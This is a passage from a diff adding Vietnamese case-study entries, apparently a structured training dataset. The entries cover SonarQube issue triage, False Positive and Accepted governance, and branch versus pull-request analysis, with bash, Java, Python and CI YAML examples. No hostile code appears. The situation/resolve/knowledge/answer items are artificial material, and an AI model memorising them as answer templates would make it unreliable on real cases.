+        resolve: "Phân tách rạch ròi ba nhóm trên dashboard và trong quy trình review: Bugs (lỗi logic/runtime ảnh hưởng độ tin cậy), Vulnerabilities (lỗ hổng bảo mật đã có đường khai thác rõ cần sửa ngay) và Security Hotspots (điểm mã nhạy cảm cần con người đánh giá ngữ cảnh xem có an toàn hay không), đồng thời đào tạo nhóm đọc đúng loại vấn đề trước khi đánh giá độ khẩn cấp."
+        knowledge: "Các công cụ đánh giá hiện đại tách biệt Vulnerability (đã xác định lỗ hổng) khỏi Security Hotspot (vùng nhạy cảm bảo mật chưa chắc là lỗi, đòi hỏi review ngữ cảnh thủ công) và Code Smell/Bug để tránh đánh đồng mức độ rủi ro."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Báo cáo xuất sang Jira/Slack/PR comment gom tất cả findings thành một danh sách phẳng mà không giữ thuộc tính `type` (`BUG`, `VULNERABILITY`, `SECURITY_HOTSPOT`, `CODE_SMELL`). Lập trình viên và PM nhìn thấy 45 cảnh báo đều gắn nhãn "lỗi bảo mật/chất lượng" nên hoảng loạn dừng release vì một `Security Hotspot` vô hại (ví dụ `SecureRandom` hoặc dùng regex đã kiểm soát đầu vào), hoặc ngược lại đánh giá thấp một `VULNERABILITY` thật (SQL injection) vì tưởng cũng chỉ là cảnh báo nhẹ.
+          - **Phản ví dụ lỗi:** Cảnh báo `java:S5852` (Regex có nguy cơ ReDoS — Security Hotspot) trên chuỗi regex kiểm tra hằng số nội bộ dài 8 ký tự bị hiểu nhầm là lỗ hổng nghiêm trọng ngang hàng với `java:S3649` (SQL Injection trực tiếp từ tham số HTTP — Vulnerability), làm lệch hoàn toàn thứ tự ưu tiên vá lỗi.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (Triage Classification Policy + Script tách 3 nhóm)
+
+          Bộ tài liệu chính sách và script trích xuất tách rạch ròi 3 luồng xử lý từ máy chủ phân tích:
+
+          ```yaml
+          # docs/triage-classification-policy.yml
+          issue_categories:
+            VULNERABILITY:
+              meaning: "Lo hong bao mat da co duong khai thac (taint flow) tu nguon khong tin cay toi sink nguy hiem."
+              example: "java:S3649 (SQL Injection), java:S5131 (XSS)"
+              action: "SUA NGAY truoc khi merge (chan Quality Gate)."
+              sla_hours: 24
+
+            BUG:
+              meaning: "Loi logic hoac runtime chac chan/rat co kha nang xay ra (NPE, dong stream sai, deadlock)."
+              example: "java:S2259 (Null pointer dereference), java:S2095 (Unclosed resource)"
+              action: "Sua truoc khi merge tren New Code; dua vao sprint hien tai voi Overall Code CRITICAL."
+              sla_hours: 48
+
+            SECURITY_HOTSPOT:
+              meaning: "Vung ma nhay cam bao mat; KHONG phai lo hong mac dinh, can con nguoi xem ngu canh."
+              example: "java:S2068 (chuoi giong password trong test/config), java:S5852 (regex), java:S4507 (debug mode)"
+              action: "Review thu cong de xac nhan SAFE hay TO_FIX (yeu cau new_security_hotspots_reviewed = 100%)."
+              sla_hours: 48
+          ```
+
+          ```bash
+          #!/usr/bin/env bash
+          # scripts/fetch-separated-triage.sh - Tach 3 danh sach rieng biet thay vi gop chung
+          set -euo pipefail
+
+          SONAR_HOST="https://sonarqube.internal"
+          PROJECT_KEY="payment-gateway"
+
+          echo "=== 1. CONFIRMED VULNERABILITIES (Sua ngay) ==="
+          curl -sS -u "${SONAR_TOKEN}:" \
+            "${SONAR_HOST}/api/issues/search?componentKeys=${PROJECT_KEY}&types=VULNERABILITY&resolved=false&ps=20" \
+            | jq -r '.issues[] | "[\(.severity)] \(.rule) - \(.component):\(.line // 0) - \(.message)"'
+
+          echo "=== 2. RELIABILITY BUGS (Loi logic/runtime) ==="
+          curl -sS -u "${SONAR_TOKEN}:" \
+            "${SONAR_HOST}/api/issues/search?componentKeys=${PROJECT_KEY}&types=BUG&resolved=false&ps=20" \
+            | jq -r '.issues[] | "[\(.severity)] \(.rule) - \(.component):\(.line // 0) - \(.message)"'
+
+          echo "=== 3. SECURITY HOTSPOTS TO REVIEW (Can danh gia ngu canh) ==="
+          curl -sS -u "${SONAR_TOKEN}:" \
+            "${SONAR_HOST}/api/hotspots/search?projectKey=${PROJECT_KEY}&status=TO_REVIEW&ps=20" \
+            | jq -r '.hotspots[] | "[\(.vulnerabilityProbability)] \(.ruleKey) - \(.component):\(.line // 0) - \(.message)"'
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Chạy kiểm chứng tách 3 luồng triage trên project mẫu:**
+            ```bash
+            bash scripts/fetch-separated-triage.sh
+            ```
+            Xác nhận bản tin thông báo gửi lên PR/Slack hiển thị 3 mục riêng: `Vulnerabilities (Action Required)`, `Bugs`, và `Security Hotspots (Needs Context Review)` thay vì một con số tổng mơ hồ.
+          - **Case biên thực hành:**
+            1. Với `Security Hotspot` dùng `MessageDigest.getInstance("MD5")` để tạo cache key không liên quan mật mã: đánh dấu `Safe` kèm lý do `"Non-cryptographic cache key only"`, không để lộ nhầm thành Vulnerability.
+            2. Với `Security Hotspot` dùng `MD5` để băm mật khẩu người dùng: chuyển trạng thái sang `Fixed` sau khi đổi sang Argon2/BCrypt.
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        situation: "Một cảnh báo về tài nguyên chưa đóng được lặp lại ở lớp dùng framework quản lý vòng đời tự động; người phát triển đề xuất đánh dấu false positive nhưng nhóm chưa có tiêu chí ghi nhận bằng chứng và người phê duyệt."
+        resolve: "Ban hành quy chuẩn quản trị ngoại lệ (Exception Governance): yêu cầu người đề xuất đánh dấu `False Positive` phải ghi chú thích rõ cơ chế framework đóng tài nguyên (kèm link tài liệu/test xác nhận không rò rỉ), tách quyền tự phê duyệt bằng cách yêu cầu Tech Lead hoặc Security Champion duyệt xác nhận thay vì lập trình viên tự đánh dấu để qua gate, và rà soát định kỳ các mục ngoại lệ."
+        knowledge: "Đánh dấu `False Positive` là một hành động thay đổi kết luận kiểm tra của Quality Gate; nếu thiếu tiêu chí bằng chứng và kiểm soát phân tách vai trò (peer/lead approval), nút bỏ qua cảnh báo dễ bị lạm dụng để né cổng chất lượng."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Lập trình viên tự bấm `False Positive` trên rule `java:S2095` (*Resources should be closed*) với ghi chú sơ sài `"framework handles it"`, không có bằng chứng test xác nhận phương thức `close()` thực sự được gọi khi container shutdown/request kết thúc, và không có bước peer/lead review.
+          - **Phản ví dụ lỗi:** Một lớp `ExportController` trả về `InputStream` được framework dọn đúng, nhưng một lớp khác `BatchImportHelper` lại mở `InputStream` lưu vào danh sách tạm thời không đăng ký với container quản lý vòng đời. Vì thói quen tự đánh dấu `False Positive` không cần bằng chứng, cảnh báo rò rỉ file descriptor thật ở `BatchImportHelper` cũng bị đóng luôn, gây lỗi `Too many open files` trên production sau 48 giờ chạy.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (Before -> After Java Verification + Exception Policy)
+
+          Chương trình kiểm chứng cơ chế framework quản lý `AutoCloseable` (bằng chứng thực tế phân biệt giữa trường hợp container thực sự gọi `close()` với trường hợp rò rỉ), đi kèm mẫu chuẩn phê duyệt ngoại lệ:
+
+          ```java
+          import java.io.Closeable;
+          import java.util.ArrayList;
+          import java.util.List;
+          import java.util.concurrent.atomic.AtomicBoolean;
+
+          public class ResourceLifecycleGovernanceDemo {
+
+              static final class TrackedResource implements Closeable {
+                  private final String id;
+                  private final AtomicBoolean closed = new AtomicBoolean(false);
+
+                  TrackedResource(String id) { this.id = id; }
+                  public String id() { return id; }
+                  public boolean isClosed() { return closed.get(); }
+
+                  @Override
+                  public void close() {
+                      closed.set(true);
+                  }
+              }
+
+              // Mo phong framework container quan ly lifecycle (vd: Spring DisposableBean / JUnit @RegisterExtension)
+              static final class FrameworkContainer implements Closeable {
+                  private final List<Closeable> managed = new ArrayList<>();
+
+                  <T extends Closeable> T register(T resource) {
+                      managed.add(resource);
+                      return resource;
+                  }
+
+                  @Override
+                  public void close() {
+                      for (Closeable c : managed) {
+                          try { c.close(); } catch (Exception ignored) {}
+                      }
+                  }
+              }
+
+              // ================= BEFORE: Mo resource nhung KHONG dang ky vao container -> ro ri that! =================
+              static TrackedResource legacyOpenWithoutRegistration() {
+                  return new TrackedResource("UNMANAGED-STREAM");
+              }
+
+              // ================= AFTER: Dang ky vao container + bang chung test xac nhan close() duoc goi =================
+              static TrackedResource frameworkManagedOpen(FrameworkContainer container) {
+                  TrackedResource res = new TrackedResource("MANAGED-STREAM");
+                  return container.register(res);
+              }
+
+              // Quy tac kiem tra truoc khi cho phep danh dau False Positive
+              public record ExceptionApprovalRecord(
+                      String ruleKey,
+                      String author,
+                      String approver,
+                      String lifecycleEvidence,
+                      boolean leakTestPassed
+              ) {
+                  public boolean isValidApproval() {
+                      return author != null && approver != null && !author.equals(approver)
+                              && lifecycleEvidence != null && lifecycleEvidence.length() >= 20
+                              && leakTestPassed;
+                  }
+              }
+
+              private static void check(boolean cond, String msg) {
+                  if (!cond) throw new AssertionError(msg);
+              }
+
+              public static void main(String[] args) {
+                  TrackedResource leaked;
+                  TrackedResource managed;
+                  try (FrameworkContainer container = new FrameworkContainer()) {
+                      leaked = legacyOpenWithoutRegistration();
+                      managed = frameworkManagedOpen(container);
+                  }
+
+                  // Bang chung: resource dang ky vao container da duoc dong, con resource ngoai container bi ro ri
+                  check(managed.isClosed(), "FrameworkContainer phai dong Managed resource");
+                  check(!leaked.isClosed(), "Before minh hoa resource khong dang ky bi ro ri that su");
+
+                  // Kiem tra quy trinh phe duyet ngoai le (tach vai tro Author != Approver)
+                  ExceptionApprovalRecord selfApproved = new ExceptionApprovalRecord(
+                          "java:S2095", "dev-a", "dev-a", "framework", true);
+                  check(!selfApproved.isValidApproval(), "Khong cho phep tac gia tu phe duyet False Positive");
+
+                  ExceptionApprovalRecord validApproval = new ExceptionApprovalRecord(
+                          "java:S2095", "dev-a", "tech-lead-b",
+                          "Dang ky qua FrameworkContainer.register(), xac nhan bang ResourceLifecycleTest",
+                          managed.isClosed());
+                  check(validApproval.isValidApproval(), "Phe duyet co bang chung & tach vai tro phai hop le");
+
+                  System.out.println("ResourceLifecycleGovernanceDemo PASSED");
+              }
+          }
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Biên dịch chương trình kiểm chứng quản trị ngoại lệ và kiểm tra quyền hạn trên máy chủ phân tích:**
+            ```bash
+            javac ResourceLifecycleGovernanceDemo.java && java ResourceLifecycleGovernanceDemo
+            # Kiem tra tren SonarQube: thu hoi quyen 'Administer Issues' (Resolve as False Positive/Won't Fix)
+            # khoi nhom Developer chung, chi cap cho nhom Tech Leads / Security Champions
+            curl -sS -u "${SONAR_TOKEN}:" \
+              "https://sonarqube.internal/api/permissions/groups?projectKey=my-service" | jq '.groups'
+            ```
+          - **Case biên thực hành:**
+            1. Kiểm tra lại cảnh báo `java:S2095` trong trường hợp phương thức là factory trả về `InputStream` cho caller đóng: ưu tiên dùng chú thích/kiểu trả về rõ ràng (`@MustBeClosed` hoặc wrapper `try-with-resources` tại caller) thay vì lạm dụng `False Positive`.
+            2. Đặt lịch rà soát định kỳ mỗi quý toàn bộ issues có trạng thái `FALSE-POSITIVE` để mở lại nếu framework hoặc cấu hình vòng đời thay đổi.
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        situation: "Hai nhóm xử lý cùng một rule khác nhau: nhóm A sửa ngay, nhóm B đánh dấu chấp nhận rủi ro không có thời hạn; khi tổng hợp dashboard, lãnh đạo không thể so sánh mức nợ kỹ thuật còn tồn tại."
+        resolve: "Chuẩn hóa chính sách phân loại trạng thái (`Accepted` / `Won't Fix` vs `False Positive`): mọi trường hợp chấp nhận rủi ro chỉ được dùng khi có lý do nghiệp vụ chính đáng, bắt buộc gắn ngày hết hạn (review date / TTL) hoặc liên kết tới ticket nợ kỹ thuật tương ứng trong backlog, và đưa số lượng cảnh báo `Accepted` theo từng nhóm vào báo cáo minh bạch bên cạnh chỉ số issues mở."
+        knowledge: "Đánh dấu chấp nhận rủi ro vô thời hạn làm biến mất nợ kỹ thuật khỏi chỉ số gate và phá vỡ tính so sánh giữa các đội; phân biệt rõ `False Positive` (công cụ báo sai) với `Accepted` (rủi ro có thật được tạm chấp nhận có thời hạn) bảo đảm tính trung thực của số liệu."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Máy chủ phân tích cho phép đánh dấu `Accepted` / `Won't Fix` mà không yêu cầu hạn xử lý (TTL) hay liên kết backlog ticket. Nhóm A nghiêm túc sửa 20 vấn đề tốn 2 ngày sprint; Nhóm B chọn `Accepted` cho cả 20 vấn đề trong 5 phút.
+          - **Phản ví dụ lỗi:** Trên dashboard tổng hợp chỉ hiển thị `Open Issues`, cả Nhóm A và Nhóm B đều đạt `Open Issues = 0` và `Quality Gate = PASSED`. Báo cáo điều hành kết luận hai nhóm có chất lượng mã ngang nhau, che giấu việc Nhóm B đang gánh 48 lỗi `Accepted` tồn đọng vô thời hạn.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (Audit Script chuẩn hóa Accepted TTL & Báo cáo so sánh)
+
+          Script Python dưới đây truy vấn dữ liệu từ API máy chủ phân tích để kiểm tra hợp lệ mọi issue `WONTFIX`/`ACCEPTED` (bắt buộc có tag `ttl-YYYY-MM-DD` chưa quá hạn và `jira-KEY`), đồng thời xuất bảng so sánh trung thực giữa hai nhóm:
+
+          ```python
+          #!/usr/bin/env python3
+          # scripts/audit_accepted_debt.py
+          from datetime import date
+          import re
+          import json
+
+          def audit_team_issues(issues: list[dict], today: date) -> dict:
+              summary = {"open": 0, "accepted_valid": 0, "accepted_violating_policy": 0, "false_positive": 0}
+              violations = []
+
+              for issue in issues:
+                  status = issue.get("resolution") or issue.get("status")
+                  tags = issue.get("tags", [])
+                  key = issue["key"]
+
+                  if status in ("OPEN", "CONFIRMED", "REOPENED"):
+                      summary["open"] += 1
+                  elif status == "FALSE-POSITIVE":
+                      summary["false_positive"] += 1
+                  elif status in ("WONTFIX", "ACCEPTED"):
+                      ttl_tags = [t for t in tags if re.fullmatch(r"ttl-\d{4}-\d{2}-\d{2}", t)]
+                      ticket_tags = [t for t in tags if re.fullmatch(r"jira-[a-z0-9-]+", t)]
+                      if not ttl_tags or not ticket_tags:
+                          summary["accepted_violating_policy"] += 1
+                          violations.append(f"{key}: Thieu tag bat buoc ttl-YYYY-MM-DD hoac jira-KEY")
+                          continue
+                      expiry = date.fromisoformat(ttl_tags[0].removeprefix("ttl-"))
+                      if expiry < today:
+                          summary["accepted_violating_policy"] += 1
+                          violations.append(f"{key}: Da het han chap nhan rui ro ({expiry})")
+                      else:
+                          summary["accepted_valid"] += 1
+
+              return {"summary": summary, "violations": violations}
+
+          if __name__ == "__main__":
+              sample_today = date(2026, 6, 1)
+              team_a = [
+                  {"key": "A-1", "status": "CLOSED", "resolution": "FIXED", "tags": []},
+                  {"key": "A-2", "status": "RESOLVED", "resolution": "WONTFIX", "tags": ["ttl-2026-07-01", "jira-tech-104"]},
+              ]
+              team_b = [
+                  {"key": "B-1", "status": "RESOLVED", "resolution": "WONTFIX", "tags": []},
+                  {"key": "B-2", "status": "RESOLVED", "resolution": "WONTFIX", "tags": ["ttl-2026-05-01", "jira-tech-88"]},
+              ]
+
+              res_a = audit_team_issues(team_a, sample_today)
+              res_b = audit_team_issues(team_b, sample_today)
+              print("Team A:", json.dumps(res_a))
+              print("Team B:", json.dumps(res_b))
+              assert res_a["summary"]["accepted_violating_policy"] == 0
+              assert res_b["summary"]["accepted_violating_policy"] == 2
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Chạy script kiểm toán và xuất bảng minh bạch hàng tuần:**
+            ```bash
+            python3 scripts/audit_accepted_debt.py
+            # Lay du lieu thuc te tu SonarQube API de dua vao audit:
+            curl -sS -u "${SONAR_TOKEN}:" \
+              "https://sonarqube.internal/api/issues/search?componentKeys=team-b-service&resolutions=WONTFIX,FALSE-POSITIVE&ps=100" \
+              > team-b-exceptions.json
+            ```
+          - **Case biên thực hành:**
+            1. Thử tình huống một team lách luật bằng cách gắn toàn bộ issue vào `FALSE-POSITIVE` thay vì `WONTFIX`: bổ sung cảnh báo kiểm toán khi tỷ lệ `FALSE-POSITIVE / total_resolved > 20%` để Tech Lead rà soát lại.
+            2. Khi một mục `Accepted` chạm ngày `ttl-YYYY-MM-DD`, tự động mở lại (reopen) issue đó qua API `/api/issues/do_transition?transition=reopen` để đưa về hàng đợi sprint.
+        readmeRelated:
+          anchorList: []
+  - groupID: 4
+    groupName: "Xác định mã mới và phân tích trên nhánh, pull request"
+    cases:
+      - index: 0
+        situation: "Một dự án đổi nhánh mặc định trong Git nhưng công cụ phân tích vẫn so sánh mã mới với nhánh cũ; PR sửa lỗi nhỏ bất ngờ mang theo hàng trăm issues không thuộc phần thay đổi."
+        resolve: "Cập nhật cấu hình nhánh chính (Main Branch / Reference Branch) trên dự án ở máy chủ phân tích sang tên nhánh mặc định mới (ví dụ từ `master` sang `main`), đồng thời kiểm tra cấu hình CI truyền đúng `sonar.pullrequest.base` khớp với nhánh đích của PR và thực hiện `git fetch` đầy đủ lịch sử nhánh đích (`fetch-depth: 0`) thay vì shallow clone."
+        knowledge: "Phân tích Pull Request xác định phạm vi mã mới dựa trên phép so sánh Git diff với nhánh đích (reference/base branch); sai tên nhánh gốc hoặc thiếu lịch sử Git (shallow clone) sẽ làm công cụ tính sai hoàn toàn tập dòng mã mới."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Sau khi repo Git đổi nhánh mặc định từ `master` sang `main`, trên máy chủ phân tích cấu hình Main Branch của project vẫn tên là `master` (đã đóng băng nhiều tháng trước), hoặc workflow CI vẫn truyền cứng `-Dsonar.pullrequest.base=master` hay dùng shallow clone (`fetch-depth: 1`).
+          - **Phản ví dụ lỗi:** Lập trình viên tạo PR sửa 3 dòng từ `main` vào `main`. Do công cụ đi so sánh diff giữa nhánh PR hiện tại với nhánh `master` đã lỗi thời cách đây 200 commit, toàn bộ 200 commit trong 3 tháng qua bị coi là "mã mới" của PR đó, kéo theo 140 issues cũ làm PR đỏ rực.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (Đổi nhánh mặc định + Sửa CI Pull Request Base)
+
+          ```bash
+          #!/usr/bin/env bash
+          # 1. Cap nhat Main Branch tren SonarQube server tu 'master' -> 'main'
+          set -euo pipefail
+          SONAR_HOST="https://sonarqube.internal"
+          PROJECT_KEY="checkout-service"
+
+          # Doi ten nhanh chinh hien tai (cu la master) thanh main
+          curl -sS -u "${SONAR_TOKEN}:" -X POST "${SONAR_HOST}/api/project_branches/rename" \
+            -d "project=${PROJECT_KEY}" -d "name=main"
+
+          # Dat New Code Definition cua du an tham chieu theo nhanh chinh 'main'
+          curl -sS -u "${SONAR_TOKEN}:" -X POST "${SONAR_HOST}/api/new_code_periods/set" \
+            -d "project=${PROJECT_KEY}" -d "type=REFERENCE_BRANCH" -d "value=main"
+          ```
+
+          ```yaml
+          # 2. .github/workflows/pr-inspect.yml - Lay base branch dong & fetch full history
+          name: PR Inspection
+          on:
+            pull_request:
+              branches: [ main ]
+
+          jobs:
+            sonar:
+              runs-on: ubuntu-latest
+              steps:
+                - uses: actions/checkout@v4
+                  with:
+                    # Tuyet doi khong dung shallow clone (fetch-depth: 1) khi quet PR
+                    fetch-depth: 0
+
+                - name: Ensure base branch ref is fetched for SCM diff
+                  run: git fetch origin "${{ github.base_ref }}:${{ github.base_ref }}" --depth=0 || true
+
+                - name: Build and Scan PR against dynamic base_ref
+                  env:
+                    SONAR_TOKEN: ${{ secrets.SONAR_TOKEN }}
+                  run: |
+                    mvn clean verify sonar:sonar \
+                      -Dsonar.host.url=https://sonarqube.internal \
+                      -Dsonar.pullrequest.key="${{ github.event.pull_request.number }}" \
+                      -Dsonar.pullrequest.branch="${{ github.head_ref }}" \
+                      -Dsonar.pullrequest.base="${{ github.base_ref }}"
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Kiểm chứng cấu hình nhánh và tập dòng thay đổi mà Git diff thực tế trả về:**
+            ```bash
+            git merge-base HEAD origin/main
+            git diff --stat origin/main...HEAD
+            curl -sS -u "${SONAR_TOKEN}:" \
+              "https://sonarqube.internal/api/project_branches/list?project=checkout-service"
+            ```
+            Xác nhận trường `isMain: true` nằm ở nhánh `main`, và `new_lines` trên PR khớp với số dòng thay đổi trong `git diff origin/main...HEAD`.
+          - **Case biên thực hành:**
+            1. Trường hợp PR mở vào một nhánh release (`release/v2.4`) thay vì `main`: nhờ dùng `${{ github.base_ref }}` động thay vì hardcode `main` hay `master`, scanner tự động so sánh đúng với `release/v2.4`.
+            2. Nếu repo quá lớn khiến `fetch-depth: 0` quá chậm, cân nhắc dùng blobless clone (`git clone --filter=blob:none`) để giữ nguyên cây commit lịch sử cho `git merge-base` mà vẫn tiết kiệm băng thông.
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        situation: "Sau khi đổi tên tệp Java và chuyển package, dashboard ghi nhận lượng mã mới rất lớn dù logic hầu như không đổi; nhóm cần xác minh cách công cụ xác định phạm vi New Code trước khi xử lý cảnh báo hàng loạt."
+        resolve: "Kiểm tra nguyên nhân từ cấu hình Git history trong CI (bảo đảm không dùng shallow clone làm mất khả năng nhận diện `git mv`/rename của Git SCM sensor), xác minh thiết lập New Code Period (theo phiên bản trước, số ngày hoặc reference branch) và chia tách commit đổi tên/di chuyển package thuần túy khỏi commit sửa logic để review và theo dõi tác động sạch sẽ hơn."
+        knowledge: "Công cụ phân tích liên tục dựa vào SCM blame/diff (như `git log` / `git diff`) để đánh dấu dòng mã mới và kế thừa trạng thái issue cũ khi tệp đổi tên; thiếu dữ liệu lịch sử Git đầy đủ sẽ khiến tệp đổi tên bị coi là tệp mới 100%."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Để tăng tốc clone, pipeline CI dùng `fetch-depth: 1` (shallow clone) hoặc `git checkout` không có đầy đủ lịch sử commit trước thời điểm đổi tên (`git mv` / move package). Khi thiếu lịch sử commit cha, SCM Sensor chạy `git blame` chỉ thấy một commit duy nhất trên toàn bộ tệp ở đường dẫn mới, nên đánh dấu 100% các dòng trong tệp vừa di chuyển là **New Code** và tạo lại hàng loạt cảnh báo cũ dưới dạng **New Issues**.
+          - **Phản ví dụ lỗi:** Nhóm chuyển 25 tệp từ `com.acme.legacy.*` sang `com.acme.billing.domain.*` (không đổi một dòng logic nào). Với shallow clone `fetch-depth: 1`, `New Lines` nhảy vọt lên 4.500 dòng và `New Issues` báo 68 lỗi mới khiến Quality Gate đỏ dù `git diff -M` thực tế chỉ ghi nhận `100% rename`.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (Kiểm chứng Git Rename + CI Workflow chuẩn)
+
+          ```bash
+          #!/usr/bin/env bash
+          # scripts/diagnose-scm-rename.sh - Kiem tra xem CI co bi thieu lich su Git gay mat rename detection khong
+          set -euo pipefail
+
+          TARGET_FILE="${1:-src/main/java/com/acme/billing/domain/InvoiceCalculator.java}"
+          BASE_REF="${2:-origin/main}"
+
+          echo "1. Kiem tra shallow clone:"
+          if [ "$(git rev-parse --is-shallow-repository)" = "true" ]; then
+            echo "WARNING: Repo dang o che do shallow clone -> Git SCM sensor khong the nhan dien rename va blame goc!"
+          else
+            echo "OK: Full Git history co san."
+          fi
+
+          echo "2. Kiem tra Git rename detection (-M) so voi ${BASE_REF}:"
+          git diff --summary -M "${BASE_REF}...HEAD"
+
+          echo "3. Kiem tra lich su blame xuyen qua rename (--follow):"
+          git log --follow --oneline -n 5 -- "${TARGET_FILE}"
+          ```
+
+          ```yaml
+          # .github/workflows/ci-refactor-safe.yml
+          jobs:
+            inspect:
+              runs-on: ubuntu-latest
+              steps:
+                - uses: actions/checkout@v4
+                  with:
+                    # Bat buoc de Git SCM sensor truy nguoc lich su rename & blame dung tac gia
+                    fetch-depth: 0
+                - name: Verify SCM history is not shallow
+                  run: bash scripts/diagnose-scm-rename.sh
+                - name: Run Maven & SonarScanner
+                  env:
+                    SONAR_TOKEN: ${{ secrets.SONAR_TOKEN }}
+                  run: |
+                    mvn clean verify sonar:sonar \
+                      -Dsonar.host.url=https://sonarqube.internal \
+                      -Dsonar.scm.disabled=false
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Kiểm chứng trên log của scanner và quy trình commit:**
+            ```bash
+            mvn sonar:sonar -Dsonar.host.url=https://sonarqube.internal -X | grep -i "SCM"
+            ```
+            Xác nhận log ghi nhận `SCM provider for this project is: git` và không có cảnh báo `Shallow clone detected during the analysis`.
+          - **Case biên thực hành:**
+            1. Nếu lập trình viên vừa đổi tên/chuyển package vừa sửa 40% nội dung bên trong cùng một commit, tỷ lệ tương đồng xuống dưới ngưỡng `50%` mặc định của Git rename detection khiến Git coi là xóa file cũ + tạo file mới. Do đó luôn tách thành **2 commit riêng**: Commit 1 chỉ `git mv` + đổi `package`/`import`, Commit 2 mới sửa logic.
+            2. Với các issue cũ mang sang sau khi đổi tên hợp lệ, kiểm tra trạng thái `issue` trên server xem có được kế thừa `creationDate` cũ thay vì ngày hiện tại hay không.
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        situation: "Phân tích chạy khi push lên nhánh tính năng và chạy lại lúc mở pull request, nhưng hai báo cáo có số issues khác nhau; người quản lý pipeline cần giải thích sự khác biệt về nhánh, thời điểm và ngữ cảnh phân tích."
+        resolve: "Rà soát hai ngữ cảnh: Branch Analysis quét toàn bộ nhánh tính năng (so sánh New Code theo cấu hình của nhánh đó hoặc mốc thời gian/phiên bản) trong khi Pull Request Analysis chỉ quét và báo cáo các vấn đề trên phần thay đổi so với nhánh đích của PR tại thời điểm merge-base/merge commit; thống nhất chỉ chạy PR Analysis cho các nhánh phát triển PR và Branch Analysis cho nhánh chính/release để tránh trùng lặp và hiểu nhầm số liệu."
+        knowledge: "Pull Request Analysis tập trung hẹp vào delta thay đổi giữa nhánh nguồn và nhánh đích để phản hồi nhanh khi review, còn Branch Analysis đánh giá trạng thái đầy đủ của một nhánh dài hạn theo định nghĩa New Code riêng."
+        answer: |
+          ### 1. Phân tích lỗi / Phản ví dụ
+
+          - **Nguyên nhân gốc rễ:** Workflow CI kích hoạt cả `on: push` (truyền `-Dsonar.branch.name=feature/xyz` chạy **Branch Analysis**) lẫn `on: pull_request` (truyền `-Dsonar.pullrequest.key=123` chạy **Pull Request Analysis**). Hai ngữ cảnh này có định nghĩa phạm vi khác nhau:
+            1. **Branch Analysis** báo cáo toàn bộ trạng thái nhánh và tính New Code theo `previous_version` hoặc `number of days` (ví dụ 30 ngày).
+            2. **PR Analysis** chỉ hiển thị **issues trên tập dòng thay đổi** so với nhánh đích (`sonar.pullrequest.base`) và thường quét trên merge commit giả lập (`refs/pull/123/merge`).
+          - **Phản ví dụ lỗi:** Nhánh `feature/pay` chạy push lúc 10:00 báo `45 issues` (tính cả lỗi tồn đọng trên nhánh gốc trong 30 ngày qua). Lúc 10:05 mở PR vào `main`, báo cáo PR chỉ hiển thị `2 issues` (chỉ phần code mới trong PR). Hai trạng thái xung đột khiến reviewer không biết tin báo cáo nào và lãng phí gấp đôi thời gian Compute Engine.
+
+          ### 2. Hiện vật thực hành hoàn chỉnh (Before -> After CI Trigger tách bạch ngữ cảnh)
+
+          ```yaml
+          # .github/workflows/continuous-inspection.yml
+          # BEFORE (Loi): Trigger push tren moi nhanh + pull_request cung luc -> 2 bao cao xung dot
+          # on: [push, pull_request]
+          #
+          # AFTER (Chuan):
+          # - Nhanh chinh & nhanh release dai han: chay Branch Analysis
+          # - Moi nhanh tinh nang khi mo/cap nhat PR: chi chay Pull Request Analysis
+
+          name: Continuous Inspection (Branch vs PR)
+          on:
+            push:
+              branches:
+                - main
+                - 'release/**'
+            pull_request:
+              branches:
+                - main
+                - 'release/**'
+
+          jobs:
+            analyze:
+              runs-on: ubuntu-latest
+              steps:
+                - uses: actions/checkout@v4
+                  with:
+                    fetch-depth: 0
+
+                - name: Build & Generate Coverage
+                  run: mvn clean verify
+
+                - name: Run Branch Analysis (Main / Release branches only)
+                  if: github.event_name == 'push'
+                  env:
+                    SONAR_TOKEN: ${{ secrets.SONAR_TOKEN }}
+                  run: |
+                    mvn sonar:sonar \
+                      -Dsonar.host.url=https://sonarqube.internal \
+                      -Dsonar.branch.name="${{ github.ref_name }}" \
+                      -Dsonar.qualitygate.wait=true
+
+                - name: Run Pull Request Analysis (Feature PR delta only)
+                  if: github.event_name == 'pull_request'
+                  env:
+                    SONAR_TOKEN: ${{ secrets.SONAR_TOKEN }}
+                  run: |
+                    mvn sonar:sonar \
+                      -Dsonar.host.url=https://sonarqube.internal \
+                      -Dsonar.pullrequest.key="${{ github.event.pull_request.number }}" \
+                      -Dsonar.pullrequest.branch="${{ github.head_ref }}" \
+                      -Dsonar.pullrequest.base="${{ github.base_ref }}" \
+                      -Dsonar.qualitygate.wait=true
+          ```
+
+          ### 3. Cách kiểm chứng & thực hành mở rộng
+
+          - **Kiểm chứng tách bạch số liệu Branch vs PR trên API:**
+            ```bash
+            # So sanh ket qua PR #123 va nhanh main:
+            curl -sS -u "${SONAR_TOKEN}:" \
+              "https://sonarqube.internal/api/qualitygates/project_status?projectKey=my-app&pullRequest=123"
+            curl -sS -u "${SONAR_TOKEN}:" \
+              "https://sonarqube.internal/api/qualitygates/project_status?projectKey=my-app&branch=main"
+            ```
+          - **Case biên thực hành:**
